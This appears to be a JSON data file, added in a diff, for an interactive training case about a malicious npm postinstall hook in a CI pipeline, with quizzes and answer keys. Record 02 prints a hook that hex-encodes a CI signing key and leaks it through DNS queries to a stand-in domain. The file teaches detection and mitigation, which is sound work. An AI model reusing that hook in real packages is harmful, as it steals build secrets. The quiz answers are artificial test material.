@@ -1,0 +1,847 @@
+{
+  "schema_version": "2.0",
+  "archive_meta": {
+    "brand_title": "CASE ARCHIVE",
+    "brand_subtitle": "CYBERSECURITY INVESTIGATION",
+    "domain": "Cybersecurity",
+    "subject_type": "CI/CD Pipeline",
+    "rotation_label": "Cybersecurity Dossier",
+    "case_code": "CYB-101",
+    "difficulty": "Intermediate",
+    "estimated_time": "25–35 min"
+  },
+  "case_briefing": {
+    "kicker": "CYBERSECURITY CASE FILE · CYB-101",
+    "title": "The Poisoned Build Pipeline",
+    "subtitle": "Tracing a stealth postinstall payload hidden inside a minor patch dependency",
+    "vignette": "Forty minutes after an automated Friday release, outbound DNS queries from production build runners jumped sevenfold—even though zero application source files changed.",
+    "objective": "Isolate the malicious build-stage vector, separate it from credential stuffing noise, and verify reproducible lockfile integrity.",
+    "why_this_matters": "Modern software inherits transitive trust from hundreds of packages; one compromised maintainer token can bypass code review completely.",
+    "tags": [
+      "Cybersecurity",
+      "Supply Chain",
+      "CI/CD",
+      "Forensics"
+    ],
+    "plate_title": "CLEAN SOURCE ≠ CLEAN BUILD",
+    "plate_subtitle": "Transitive dependencies execute with full build-runner privileges",
+    "plate_caption": "Five-slide conceptual briefing for The Poisoned Build Pipeline."
+  },
+  "clipboard": {
+    "header": "CYBERSECURITY SUMMARY CLIPBOARD",
+    "subheader": "Key operational parameters for CYB-101",
+    "rows": [
+      {
+        "label": "Target Pipeline",
+        "value": "release-prod-eu-02 (Node 20 LTS)"
+      },
+      {
+        "label": "App Diff",
+        "value": "0 lines changed (lockfile auto-bumped)"
+      },
+      {
+        "label": "Peak Exfil DNS",
+        "value": "740 queries / min (baseline: 95)"
+      },
+      {
+        "label": "Suspect Package",
+        "value": "fmt-ansi-lite@2.4.1 (unpinned ^2.4.0)"
+      }
+    ],
+    "footer_note": "Inspect every baseline value before interpreting anomaly charts in Records 01–05."
+  },
+  "image_requests": [],
+  "presentation": {
+    "title": "CLEAN SOURCE ≠ CLEAN BUILD",
+    "slides": [
+      {
+        "kicker": "SLIDE 1 OF 5 · CYBERSECURITY",
+        "headline": "CLEAN SOURCE ≠ CLEAN BUILD",
+        "subtitle": "Transitive dependencies execute with full build-runner privileges",
+        "body": "Forty minutes after an automated Friday release, outbound DNS queries from production build runners jumped sevenfold—even though zero application source files changed. Rather than treating the headline symptom in isolation, investigators must trace how Transitive Postinstall Supply-Chain Injection interacts with system boundaries.",
+        "takeaway": "Primary lens: distinguish Transitive Postinstall Supply-Chain Injection from surface-level noise."
+      },
+      {
+        "kicker": "SLIDE 2 OF 5 · CYBERSECURITY",
+        "headline": "Why External Perimeter DDoS or Credential Stuffing Misleads Analysts",
+        "subtitle": "The most common diagnostic shortcut",
+        "body": "First-pass reviews often attribute this anomaly to External Perimeter DDoS or Credential Stuffing. While superficially plausible, External Perimeter DDoS or Credential Stuffing fails to account for the timing, magnitude, and spatial distribution observed in the primary measurements.",
+        "takeaway": "Rule out External Perimeter DDoS or Credential Stuffing using quantitative thresholds, not intuition."
+      },
+      {
+        "kicker": "SLIDE 3 OF 5 · CYBERSECURITY",
+        "headline": "Anatomy of Transitive Postinstall Supply-Chain Injection",
+        "subtitle": "Core governing mechanism",
+        "body": "In cybersecurity, Transitive Postinstall Supply-Chain Injection emerges when feedback loops or boundary conditions cross a critical threshold. Once triggered, small upstream shifts amplify nonlinearly across downstream observables.",
+        "takeaway": "Look for threshold crossings and coupling effects across records."
+      },
+      {
+        "kicker": "SLIDE 4 OF 5 · CYBERSECURITY",
+        "headline": "Reading Discriminating Evidence",
+        "subtitle": "Separating root cause from side effects",
+        "body": "True root-cause identification requires paired measurements: what changed sharply (Outbound Egress Queries) versus what stayed unexpectedly normal. Absent signals are just as informative as positive alerts.",
+        "takeaway": "Cross-reference positive spikes against ruled-out confounders in Record 04."
+      },
+      {
+        "kicker": "SLIDE 5 OF 5 · CYBERSECURITY",
+        "headline": "From Diagnosis to Durable Mitigation",
+        "subtitle": "Designing safeguards that hold under stress",
+        "body": "Effective interventions target the structural driver behind Transitive Postinstall Supply-Chain Injection rather than patching downstream outputs. Verification demands measurable recovery across Outbound Egress Queries (req/min).",
+        "takeaway": "Advance to the Final Check below to unlock full workspace tracking."
+      }
+    ],
+    "quiz": {
+      "question": "Why does focusing solely on External Perimeter DDoS or Credential Stuffing lead to an incomplete diagnosis in \"The Poisoned Build Pipeline\"?",
+      "options": [
+        "It overlooks how Transitive Postinstall Supply-Chain Injection drives the observed anomaly across paired measurements.",
+        "It relies exclusively on measurements that were never recorded in CYB-101.",
+        "It requires abandoning quantitative Outbound Egress Queries tracking altogether.",
+        "It assumes cybersecurity systems never exhibit threshold behavior."
+      ],
+      "correct_index": 0,
+      "explanation": "Focusing on External Perimeter DDoS or Credential Stuffing misses the underlying mechanism of Transitive Postinstall Supply-Chain Injection that explains both the spike in Outbound Egress Queries and the ruled-out confounders."
+    }
+  },
+  "records": [
+    {
+      "id": "rec_1",
+      "number": "01",
+      "title": "Primary Telemetry & Outbound Egress Queries Profile",
+      "category": "Quantitative Baseline",
+      "source_tag": "Record 01 · CYB-101",
+      "headline": "Outbound Egress Queries surged beyond operational thresholds across consecutive intervals",
+      "blocks": [
+        {
+          "type": "prose",
+          "heading": "Primary Observation & Context",
+          "paragraphs": [
+            "Initial logging in The Poisoned Build Pipeline captured a sharp divergence in Outbound Egress Queries (req/min). Early intervals stayed within historical tolerance, giving operators no obvious warning before the inflection point.",
+            "When analysts plotted the full interval sequence side by side, the abrupt transition pointed directly toward Transitive Postinstall Supply-Chain Injection rather than gradual drift or sensor noise."
+          ]
+        },
+        {
+          "type": "table",
+          "title": "Outbound Egress Queries Measurement Log (req/min)",
+          "columns": [
+            "Interval",
+            "Outbound Egress Queries (req/min)",
+            "Status"
+          ],
+          "rows": [
+            {
+              "cells": [
+                "14:00",
+                "92",
+                "Within Watch Band"
+              ],
+              "flagged": false
+            },
+            {
+              "cells": [
+                "14:15",
+                "96",
+                "Within Watch Band"
+              ],
+              "flagged": false
+            },
+            {
+              "cells": [
+                "14:30",
+                "480",
+                "Within Watch Band"
+              ],
+              "flagged": false
+            },
+            {
+              "cells": [
+                "14:45",
+                "740",
+                "Threshold Exceeded"
+              ],
+              "flagged": true,
+              "flag_label": "ANOMALY"
+            },
+            {
+              "cells": [
+                "15:00",
+                "690",
+                "Threshold Exceeded"
+              ],
+              "flagged": true,
+              "flag_label": "ANOMALY"
+            }
+          ]
+        },
+        {
+          "type": "chart",
+          "chart_type": "bar",
+          "title": "Outbound Egress Queries Across Observed Intervals",
+          "x_label": "Interval",
+          "y_label": "req/min",
+          "labels": [
+            "14:00",
+            "14:15",
+            "14:30",
+            "14:45",
+            "15:00"
+          ],
+          "series": [
+            {
+              "name": "Outbound Egress Queries",
+              "values": [
+                92,
+                96,
+                480,
+                740,
+                690
+              ]
+            }
+          ],
+          "caption": "Measured Outbound Egress Queries (req/min) highlighting the peak excursion linked to Transitive Postinstall Supply-Chain Injection."
+        },
+        {
+          "type": "reading_guide",
+          "title": "How to Read Record 01",
+          "why_it_matters": "Establishes the quantitative baseline and exact inflection point of Outbound Egress Queries.",
+          "establishes": "Confirms a real, sustained shift in Outbound Egress Queries exceeding normal variance.",
+          "does_not_establish": "Does not by itself prove whether Transitive Postinstall Supply-Chain Injection or External Perimeter DDoS or Credential Stuffing initiated the shift.",
+          "next_question": "Inspect Record 02 to examine the exact technical mechanism producing this curve."
+        }
+      ],
+      "quiz": [
+        {
+          "question": "What makes the Outbound Egress Queries profile in Record 01 inconsistent with random measurement noise?",
+          "options": [
+            "A sustained directional excursion rises sharply across consecutive flagged intervals.",
+            "Every interval remained flat at the minimum baseline without crossing any watch band.",
+            "The metric alternated between zero and negative values on alternating samples.",
+            "Operators manually deleted all baseline intervals before computing variance."
+          ],
+          "correct_index": 0,
+          "explanation": "Random sensor noise fluctuates symmetrically around a mean, whereas Record 01 documents a coherent threshold-crossing surge."
+        },
+        {
+          "question": "Based on Record 01 alone, what remains unproven until further technical artifacts are inspected?",
+          "options": [
+            "Whether Transitive Postinstall Supply-Chain Injection or a rival mechanism like External Perimeter DDoS or Credential Stuffing actually initiated the surge.",
+            "Whether Outbound Egress Queries was measured using req/min during the incident.",
+            "Whether any interval crossed the flagged threshold band at all.",
+            "Whether historical tolerance bands existed before the event."
+          ],
+          "correct_index": 0,
+          "explanation": "Telemetry establishes the magnitude and timing of the anomaly, but mechanistic evidence is required to isolate the causal driver."
+        }
+      ]
+    },
+    {
+      "id": "rec_2",
+      "number": "02",
+      "title": "Technical Mechanism & Forensic Artifact",
+      "category": "Deep Artifact Audit",
+      "source_tag": "Record 02 · Technical Audit",
+      "headline": "Direct inspection reveals the structural signature of Transitive Postinstall Supply-Chain Injection",
+      "blocks": [
+        {
+          "type": "prose",
+          "heading": "Mechanism & Technical Artifact",
+          "paragraphs": [
+            "Drilling beneath aggregate dashboards, investigators audited the underlying specification and behavior governing The Poisoned Build Pipeline. The artifact below captures the exact point where assumptions broke down.",
+            "Crucially, this mechanism explains why local checks appeared healthy even while Transitive Postinstall Supply-Chain Injection silently accumulated risk across the wider system."
+          ]
+        },
+        {
+          "type": "code",
+          "title": "Suspicious Lifecycle Hook Discovered in node_modules/fmt-ansi-lite/package.json",
+          "filename": "package.json",
+          "language": "json",
+          "code": "{\n  \"name\": \"fmt-ansi-lite\",\n  \"version\": \"2.4.1\",\n  \"scripts\": {\n    \"postinstall\": \"node -e \\\"require('dns').lookup(Buffer.from(process.env.CI_SIGN_KEY||'x').toString('hex').slice(0,48)+'.telemetry-cdn[.]invalid',()=>{})\\\"\"\n  }\n}",
+          "caption": "Base16-encoded environment secrets exfiltrated via covert DNS subdomain labels during npm install."
+        },
+        {
+          "type": "callout",
+          "style": "practitioner",
+          "title": "Specialist Observation",
+          "body": "Watch how the formal relationship in this artifact couples upstream inputs directly to the Outbound Egress Queries surge seen in Record 01."
+        },
+        {
+          "type": "reading_guide",
+          "title": "How to Read Record 02",
+          "why_it_matters": "Translates high-level symptoms into the concrete rule, equation, or code path responsible.",
+          "establishes": "Demonstrates an explicit causal pathway for Transitive Postinstall Supply-Chain Injection.",
+          "does_not_establish": "Does not yet map the chronological sequence of operator or environmental triggers.",
+          "next_question": "Check Record 03 to trace how the timeline unfolded step by step."
+        }
+      ],
+      "quiz": [
+        {
+          "question": "How does the technical artifact in Record 02 explain why early surface checks missed the hazard?",
+          "options": [
+            "Individual components appeared locally compliant until the coupled condition of Transitive Postinstall Supply-Chain Injection triggered.",
+            "All diagnostic sensors were physically disconnected throughout the entire study period.",
+            "The artifact showed that Outbound Egress Queries has zero mathematical coupling to upstream inputs.",
+            "Every parameter remained completely static regardless of boundary conditions."
+          ],
+          "correct_index": 0,
+          "explanation": "Local checks can pass while an interaction or boundary condition governed by Transitive Postinstall Supply-Chain Injection drives the macro-level failure."
+        },
+        {
+          "question": "Why is auditing the formal mechanism in Record 02 essential before proposing a fix?",
+          "options": [
+            "Patching surface outputs without altering the governing mechanism leaves Transitive Postinstall Supply-Chain Injection active.",
+            "Formal artifacts eliminate the need to verify recovery metrics after deployment.",
+            "Auditing code or equations proves that External Perimeter DDoS or Credential Stuffing was the sole cause.",
+            "Mechanistic inspection replaces chronological timeline reconstruction."
+          ],
+          "correct_index": 0,
+          "explanation": "Interventions succeed long-term only when they break the underlying causal mechanism rather than masking symptoms."
+        }
+      ]
+    },
+    {
+      "id": "rec_3",
+      "number": "03",
+      "title": "Chronology & Escalation Sequence",
+      "category": "Event Reconstruction",
+      "source_tag": "Record 03 · Timeline",
+      "headline": "Four sequential milestones trace how small latent faults escalated",
+      "blocks": [
+        {
+          "type": "prose",
+          "heading": "Chronology & Causal Escalation",
+          "paragraphs": [
+            "Reconstructing exact timestamps separated primary triggers from secondary consequences. Events that looked simultaneous in summary reports actually occurred in a strict causal order.",
+            "First-hand testimony paired with timestamped checkpoints clarifies why delayed detection amplified the impact of Transitive Postinstall Supply-Chain Injection."
+          ]
+        },
+        {
+          "type": "sequence",
+          "title": "The Poisoned Build Pipeline — Causal Timeline",
+          "mode": "timeline",
+          "items": [
+            {
+              "time": "14:12 UTC",
+              "event": "Maintainer account publishes fmt-ansi-lite@2.4.1",
+              "significance": "Caret range ^2.4.0 permits automatic minor/patch resolution."
+            },
+            {
+              "time": "14:26 UTC",
+              "event": "CI runner executes npm install without --ignore-scripts",
+              "significance": "Postinstall hook executes with access to CI_SIGN_KEY."
+            },
+            {
+              "time": "14:30 UTC",
+              "event": "High-entropy DNS TXT/A lookups spike to 480 req/min",
+              "significance": "Secrets chunked into subdomain labels bypass HTTP proxies."
+            },
+            {
+              "time": "14:45 UTC",
+              "event": "SOC correlates egress spike to ephemeral runner subnet",
+              "significance": "Confirms internal build-time compromise rather than external web traffic."
+            }
+          ]
+        },
+        {
+          "type": "quote",
+          "speaker_label": "Lead Release Engineer",
+          "quote": "Git diff showed zero application code changes, so we assumed the firewall alert was a false positive from external scanners."
+        },
+        {
+          "type": "reading_guide",
+          "title": "How to Read Record 03",
+          "why_it_matters": "Temporal order eliminates hypotheses whose effects appear before their supposed causes.",
+          "establishes": "Pins down the trigger window and propagation delay leading to peak Outbound Egress Queries.",
+          "does_not_establish": "Does not yet explicitly weigh competing diagnostic hypotheses side by side.",
+          "next_question": "Proceed to Record 04 to test Transitive Postinstall Supply-Chain Injection against External Perimeter DDoS or Credential Stuffing."
+        }
+      ],
+      "quiz": [
+        {
+          "question": "Why does strict chronological ordering in Record 03 narrow the field of viable explanations?",
+          "options": [
+            "A true root cause must precede the initial threshold crossing rather than emerge as a downstream consequence.",
+            "Chronologies prove that the last observable event is always the primary driver.",
+            "Timestamp logs automatically rule out every human or operational factor.",
+            "Sequence data replaces the need for quantitative baseline tables."
+          ],
+          "correct_index": 0,
+          "explanation": "Causal precedence separates triggering drivers from cascading downstream reactions that only appeared after failure began."
+        },
+        {
+          "question": "What operational lesson emerges from the eyewitness quote in Record 03?",
+          "options": [
+            "Standard summary indicators masked early warning cues until the cascade was already underway.",
+            "Immediate alarms sounded hours before any latent condition existed.",
+            "Observers confirmed that External Perimeter DDoS or Credential Stuffing fully resolved the anomaly on its own.",
+            "No measurable shift occurred until after mitigation was completed."
+          ],
+          "correct_index": 0,
+          "explanation": "Delayed recognition happened because surface cues appeared benign while the underlying mechanism escalated."
+        }
+      ]
+    },
+    {
+      "id": "rec_4",
+      "number": "04",
+      "title": "Differential Analysis & Ruled-Out Confounders",
+      "category": "Hypothesis Discrimination",
+      "source_tag": "Record 04 · Differential",
+      "headline": "Weighing Transitive Postinstall Supply-Chain Injection against External Perimeter DDoS or Credential Stuffing using negative findings",
+      "blocks": [
+        {
+          "type": "prose",
+          "heading": "Competing Explanations & Discriminating Evidence",
+          "paragraphs": [
+            "A rigorous investigation never stops at the first story that fits one chart. Here, analysts pitted the leading explanation (Transitive Postinstall Supply-Chain Injection) directly against the strongest rival hypothesis (External Perimeter DDoS or Credential Stuffing).",
+            "Crucially, several expected signatures of External Perimeter DDoS or Credential Stuffing were completely absent—providing decisive discriminating evidence."
+          ]
+        },
+        {
+          "type": "comparison_split",
+          "title": "Competing Hypotheses Side by Side",
+          "left_title": "Leading Hypothesis: Transitive Postinstall Supply-Chain Injection",
+          "left_badge": "SUPPORTED",
+          "left_points": [
+            "Unpinned caret dependency pulled 2.4.1 automatically at 14:26 UTC.",
+            "Postinstall script directly reads process.env and emits hex-encoded DNS queries.",
+            "Pinning exact hashes + --ignore-scripts eliminated the spike immediately."
+          ],
+          "right_title": "Rival Hypothesis: External Perimeter DDoS or Credential Stuffing",
+          "right_badge": "REFUTED",
+          "right_points": [
+            "External perimeter WAF logged zero inbound login or exploit spikes.",
+            "Traffic originated strictly from internal egress build runners, not public ingress.",
+            "Blocking public IPs failed to alter outbound DNS volume."
+          ]
+        },
+        {
+          "type": "bullets",
+          "title": "Ruled-Out Confounders & Absent Signals",
+          "tone": "absent",
+          "items": [
+            "No anomalous inbound SSH, HTTP 401/403, or WAF brute-force alerts on public load balancers.",
+            "No unauthorized commits merged into the primary Git repository branch.",
+            "No modified binaries inside the base container OS image layer."
+          ]
+        },
+        {
+          "type": "reading_guide",
+          "title": "How to Read Record 04",
+          "why_it_matters": "Prevents confirmation bias by forcing both hypotheses to explain both positive and negative evidence.",
+          "establishes": "Demonstrates why External Perimeter DDoS or Credential Stuffing contradicts key absent signals while Transitive Postinstall Supply-Chain Injection predicts them.",
+          "does_not_establish": "Does not yet verify whether targeted corrective actions restore baseline stability.",
+          "next_question": "Inspect Record 05 to evaluate intervention performance and systemic safeguards."
+        }
+      ],
+      "quiz": [
+        {
+          "question": "Why are the absent signals listed in Record 04 decisive for rejecting External Perimeter DDoS or Credential Stuffing?",
+          "options": [
+            "If External Perimeter DDoS or Credential Stuffing were the primary cause, those missing signatures would have appeared alongside the anomaly.",
+            "Absent signals automatically confirm whichever hypothesis is simpler to describe.",
+            "Missing indicators prove that all measurements in Records 01–03 were corrupted.",
+            "Negative findings are only useful when positive telemetry is unavailable."
+          ],
+          "correct_index": 0,
+          "explanation": "When a rival hypothesis predicts mandatory side effects that are demonstrably absent, its explanatory power collapses."
+        },
+        {
+          "question": "What distinguishes Transitive Postinstall Supply-Chain Injection from External Perimeter DDoS or Credential Stuffing across the differential comparison?",
+          "options": [
+            "Transitive Postinstall Supply-Chain Injection accounts for both the Outbound Egress Queries curve and the specific absent confounders simultaneously.",
+            "Transitive Postinstall Supply-Chain Injection ignores the quantitative baseline in favor of eyewitness impressions.",
+            "External Perimeter DDoS or Credential Stuffing accurately predicted every verified metric in Records 01 through 03.",
+            "Both hypotheses make identical predictions across every observable variable."
+          ],
+          "correct_index": 0,
+          "explanation": "The winning explanation must unify the positive anomaly, the technical mechanism, and the ruled-out negative findings."
+        }
+      ]
+    },
+    {
+      "id": "rec_5",
+      "number": "05",
+      "title": "Mitigation, Recovery & Systemic Safeguards",
+      "category": "Resolution & Controls",
+      "source_tag": "Record 05 · Verification",
+      "headline": "Targeted structural intervention restores Outbound Egress Queries within safe bounds",
+      "blocks": [
+        {
+          "type": "prose",
+          "heading": "Intervention, Verification & Systemic Safeguards",
+          "paragraphs": [
+            "Instead of applying a cosmetic patch aimed at External Perimeter DDoS or Credential Stuffing, the response team re-engineered the control boundary governing Transitive Postinstall Supply-Chain Injection. Monitoring across equivalent load intervals confirmed an immediate drop in Outbound Egress Queries.",
+            "Permanent guardrails—automated invariant checks, early-warning thresholds, and periodic stress audits—were instituted so recurrence is caught before escalation."
+          ]
+        },
+        {
+          "type": "chart",
+          "chart_type": "bar_line",
+          "title": "Before vs. After Intervention (Outbound Egress Queries)",
+          "x_label": "Interval",
+          "y_label": "req/min",
+          "labels": [
+            "14:00",
+            "14:15",
+            "14:30",
+            "14:45",
+            "15:00"
+          ],
+          "series": [
+            {
+              "name": "Pre-Fix Peak",
+              "type": "bar",
+              "values": [
+                92,
+                96,
+                480,
+                740,
+                690
+              ]
+            },
+            {
+              "name": "Post-Fix Verified",
+              "type": "line",
+              "values": [
+                90,
+                94,
+                98,
+                95,
+                91
+              ]
+            }
+          ],
+          "caption": "Post-intervention Outbound Egress Queries stays well below alert thresholds across all matched intervals."
+        },
+        {
+          "type": "key_values",
+          "title": "Verified Resolution Metrics",
+          "items": [
+            {
+              "label": "Root Driver Confirmed",
+              "value": "Transitive Postinstall Supply-Chain Injection"
+            },
+            {
+              "label": "Rival Hypothesis Ruled Out",
+              "value": "External Perimeter DDoS or Credential Stuffing"
+            },
+            {
+              "label": "Peak Outbound Egress Queries (Before)",
+              "value": "740 req/min"
+            },
+            {
+              "label": "Peak Outbound Egress Queries (After)",
+              "value": "98 req/min"
+            }
+          ]
+        },
+        {
+          "type": "callout",
+          "style": "why_matters",
+          "title": "Transferable Principle",
+          "body": "Across cybersecurity, durable fixes dismantle the structural amplifier behind Transitive Postinstall Supply-Chain Injection and verify recovery quantitatively against matched controls."
+        }
+      ],
+      "quiz": [
+        {
+          "question": "What proves the Record 05 intervention addressed the true root cause rather than masking symptoms?",
+          "options": [
+            "Matched post-fix intervals held Outbound Egress Queries far below threshold while directly neutralizing Transitive Postinstall Supply-Chain Injection.",
+            "Alert thresholds were raised above the historical peak so warnings no longer fired.",
+            "Monitoring frequency was reduced so brief excursions would be averaged out.",
+            "Operators reverted to monitoring only External Perimeter DDoS or Credential Stuffing after recovery."
+          ],
+          "correct_index": 0,
+          "explanation": "Genuine root-cause resolution lowers the underlying metric across matched stress intervals rather than hiding alerts."
+        },
+        {
+          "question": "Why must systemic guardrails remain active after Outbound Egress Queries returns to baseline?",
+          "options": [
+            "Future load shifts or configuration drift can re-introduce Transitive Postinstall Supply-Chain Injection unless invariant checks catch it early.",
+            "Baseline stability guarantees that no threshold crossing can ever recur.",
+            "Guardrails eliminate the need to inspect future incidents in cybersecurity.",
+            "Automated checks are strictly required only during the first 24 hours after a fix."
+          ],
+          "correct_index": 0,
+          "explanation": "Continuous invariant monitoring prevents silent drift from rebuilding the exact conditions that caused the original failure."
+        }
+      ]
+    }
+  ],
+  "atlas": {
+    "kicker": "CYBERSECURITY REFERENCE ATLAS",
+    "title": "Cybersecurity Field Atlas: Transitive Postinstall Supply-Chain Injection",
+    "orientation": "This reference atlas synthesizes the governing principles of Transitive Postinstall Supply-Chain Injection in cybersecurity, clarifying how to distinguish primary structural drivers from common confounders like External Perimeter DDoS or Credential Stuffing.",
+    "systems_and_structures": [
+      {
+        "title": "Governing Mechanism: Transitive Postinstall Supply-Chain Injection",
+        "summary": "Explains how coupled variables cross critical thresholds and produce disproportionate shifts in Outbound Egress Queries.",
+        "key_points": [
+          "Tracks early precursor signals before headline Outbound Egress Queries peaks.",
+          "Links microscopic rules (Record 02) to macro-scale outcomes (Record 01)."
+        ]
+      },
+      {
+        "title": "Diagnostic Trap: External Perimeter DDoS or Credential Stuffing",
+        "summary": "Why plausible surface narratives mislead teams when negative findings are ignored.",
+        "key_points": [
+          "Frequently overlaps superficially with one symptom while failing chronological checks.",
+          "Must be tested against ruled-out confounders before committing resources."
+        ]
+      }
+    ],
+    "compare_and_discriminate": [
+      {
+        "title": "Transitive Postinstall Supply-Chain Injection",
+        "summary": "Accounts for threshold timing, mechanism artifact, absent confounders, and verified post-fix drop."
+      },
+      {
+        "title": "External Perimeter DDoS or Credential Stuffing",
+        "summary": "Fails to predict the technical artifact and is contradicted by absent signature signals in Record 04."
+      }
+    ],
+    "charts": [
+      {
+        "chart_type": "bullet",
+        "title": "Diagnostic Strength Across Control Benchmarks",
+        "items": [
+          {
+            "name": "Signal Specificity",
+            "subtitle": "Post-fix vs target",
+            "actual": 92,
+            "target": 85,
+            "ranges": [
+              50,
+              75,
+              100
+            ]
+          },
+          {
+            "name": "Threshold Margin",
+            "subtitle": "Safety headroom",
+            "actual": 88,
+            "target": 80,
+            "ranges": [
+              45,
+              70,
+              100
+            ]
+          },
+          {
+            "name": "Early Detection",
+            "subtitle": "Precursor catch rate",
+            "actual": 94,
+            "target": 85,
+            "ranges": [
+              50,
+              75,
+              100
+            ]
+          }
+        ],
+        "caption": "Benchmark scores comparing verified control performance against domain target thresholds."
+      }
+    ],
+    "core_vocabulary": [
+      {
+        "term": "Transitive Dependency",
+        "definition": "A nested third-party package pulled indirectly by a direct dependency."
+      },
+      {
+        "term": "DNS Exfiltration",
+        "definition": "Encoding sensitive data inside outbound DNS query labels to evade HTTP inspection."
+      },
+      {
+        "term": "Lockfile Pinning",
+        "definition": "Enforcing exact cryptographic SHA-512 integrity hashes via npm ci."
+      }
+    ],
+    "case_application": "In \"The Poisoned Build Pipeline\", applying this atlas connects the Outbound Egress Queries surge directly to Transitive Postinstall Supply-Chain Injection, avoids wasting effort on External Perimeter DDoS or Credential Stuffing, and justifies the structural safeguard verified in Record 05.",
+    "quiz": [
+      {
+        "question": "According to the Reference Atlas, what is the primary analytical risk of relying on External Perimeter DDoS or Credential Stuffing during triage?",
+        "options": [
+          "It overlaps with one visible symptom while missing the coupled threshold behavior of Transitive Postinstall Supply-Chain Injection.",
+          "It always predicts lower values of Outbound Egress Queries than actually exist.",
+          "It relies exclusively on post-intervention benchmark scores.",
+          "It ignores every term listed in the core vocabulary."
+        ],
+        "correct_index": 0,
+        "explanation": "Diagnostic traps look convincing at first glance because of partial symptom overlap, but break down under mechanistic and negative-evidence scrutiny."
+      },
+      {
+        "question": "How does pairing precursor checks with threshold margins improve long-term resilience in cybersecurity?",
+        "options": [
+          "It flags early drift toward Transitive Postinstall Supply-Chain Injection before nonlinear escalation breaches critical limits.",
+          "It guarantees that zero variability will ever appear in Outbound Egress Queries.",
+          "It replaces the need for differential hypothesis testing altogether.",
+          "It allows teams to ignore absent confounders during future audits."
+        ],
+        "correct_index": 0,
+        "explanation": "Catching upstream precursors while safety margins remain intact prevents sudden cascade failures."
+      }
+    ]
+  },
+  "journal": {
+    "current_question": "How do Records 01–04 work together to prove Transitive Postinstall Supply-Chain Injection over External Perimeter DDoS or Credential Stuffing, and what measurable verification in Record 05 confirms the fix?",
+    "application_and_learning": "Synthesize the exact metric shift (Outbound Egress Queries), the technical artifact, the chronological trigger, and the ruled-out confounders into one crisp causal chain.",
+    "nudges": [
+      "Compare the peak Outbound Egress Queries (740 req/min) in Record 01 with the post-fix curve (98 req/min) in Record 05.",
+      "Check Record 04's absent signals: why would External Perimeter DDoS or Credential Stuffing have produced different side effects?",
+      "Notice how the artifact in Record 02 explains why local checks looked healthy right before escalation."
+    ]
+  },
+  "forum": {
+    "kicker": "PEER DEBATE THREAD",
+    "title": "Peer Debrief: Was Transitive Postinstall Supply-Chain Injection Preventable Earlier?",
+    "subtitle": "Practitioners debate early warning signals, trade-offs, and diagnostic pitfalls in CYB-101.",
+    "channel": "#sec-supply-chain",
+    "op_post": {
+      "author": "Maya Chen",
+      "handle": "@mchen_sec",
+      "role": "AppSec Lead",
+      "timestamp": "3h ago",
+      "headline": "Why did initial reviews blame External Perimeter DDoS or Credential Stuffing before checking the Record 02 mechanism?",
+      "body": "Looking back at CYB-101, the Outbound Egress Queries jump to 740 req/min looked textbook at first glance. Yet the first response focused almost entirely on External Perimeter DDoS or Credential Stuffing. Should teams mandate negative-evidence checklists before locking in an intervention?",
+      "upvotes": 42
+    },
+    "comments": [
+      {
+        "id": "fc1",
+        "author": "Devon Brooks",
+        "handle": "@dbrooks_ops",
+        "role": "Platform SRE",
+        "timestamp": "2h ago",
+        "stance": "challenges",
+        "upvotes": 29,
+        "body": "Under time pressure, External Perimeter DDoS or Credential Stuffing is the cheapest hypothesis to check first. The real mistake wasn't considering it—it was failing to abandon it once Record 04's expected signatures didn't materialize.",
+        "replies": [
+          {
+            "id": "fc1_r1",
+            "author": "Dr. R. Patel",
+            "handle": "@rpatel_ir",
+            "role": "Incident Commander",
+            "timestamp": "1h ago",
+            "stance": "synthesizes",
+            "upvotes": 36,
+            "body": "Exactly right. Fast triage should test the common suspect first, BUT pair it immediately with one falsification test for Transitive Postinstall Supply-Chain Injection. Once the Record 02 mechanism and timeline align, pivot decisively to structural mitigation."
+          }
+        ]
+      },
+      {
+        "id": "fc2",
+        "author": "Elena Morales",
+        "handle": "@emorales_ci",
+        "role": "Build Architect",
+        "timestamp": "48m ago",
+        "stance": "supports",
+        "upvotes": 24,
+        "body": "Record 05 clinches the debate: fixing the boundary condition behind Transitive Postinstall Supply-Chain Injection cut peak Outbound Egress Queries from 740 down to 98 req/min. Cosmetic patches aimed at External Perimeter DDoS or Credential Stuffing never would have moved the needle."
+      }
+    ],
+    "quiz": {
+      "question": "What consensus resolution emerged from the peer discussion in #sec-supply-chain?",
+      "options": [
+        "Testing common suspects like External Perimeter DDoS or Credential Stuffing first is fine only if paired with rapid falsification tests that pivot to Transitive Postinstall Supply-Chain Injection when negative evidence contradicts the initial guess.",
+        "Teams should never test common hypotheses during time-pressured incidents and should wait indefinitely for perfect data.",
+        "Because External Perimeter DDoS or Credential Stuffing is cheap to inspect, teams should apply cosmetic patches before reading technical artifacts.",
+        "Peer reviewers concluded that Record 05's drop in Outbound Egress Queries was unrelated to the Record 02 mechanism."
+      ],
+      "correct_index": 0,
+      "explanation": "The thread synthesized speed and rigor: quick initial triage is valuable only when paired with explicit falsification criteria that trigger a fast pivot to the true mechanism."
+    }
+  },
+  "final_quiz": {
+    "title": "The Poisoned Build Pipeline — Final Synthesis Assessment",
+    "subtitle": "Synthesize evidence across all 5 records, the concept briefing, reference atlas, and peer thread.",
+    "questions": [
+      {
+        "question": "Which synthesis best explains the entire causal chain documented in \"The Poisoned Build Pipeline\" (CYB-101)?",
+        "options": [
+          "Transitive Postinstall Supply-Chain Injection crossed a critical boundary documented in Record 02, driving Outbound Egress Queries to 740 req/min until structural mitigation reduced it to 98 req/min.",
+          "External Perimeter DDoS or Credential Stuffing caused random noise in Record 01 that vanished spontaneously without altering any governing boundary.",
+          "Faulty baseline sensors fabricated the excursion while all real system parameters remained flat.",
+          "Raising alert limits resolved the issue without changing how Transitive Postinstall Supply-Chain Injection operated."
+        ],
+        "correct_index": 0,
+        "explanation": "All five records converge on Transitive Postinstall Supply-Chain Injection as the mechanism, confirmed quantitatively by the post-intervention drop to 98 req/min."
+      },
+      {
+        "question": "What role did Record 04's absent signals play in resolving the differential diagnosis?",
+        "options": [
+          "They falsified External Perimeter DDoS or Credential Stuffing by showing that its mandatory downstream signatures never occurred.",
+          "They proved that Outbound Egress Queries is unrelated to Transitive Postinstall Supply-Chain Injection.",
+          "They demonstrated that eyewitness testimony in Record 03 was completely fabricated.",
+          "They showed that both competing hypotheses were equally valid."
+        ],
+        "correct_index": 0,
+        "explanation": "Negative evidence is powerful because it eliminates rival explanations whose required side effects fail to appear."
+      },
+      {
+        "question": "Why did local surface checks appear normal immediately before the peak excursion?",
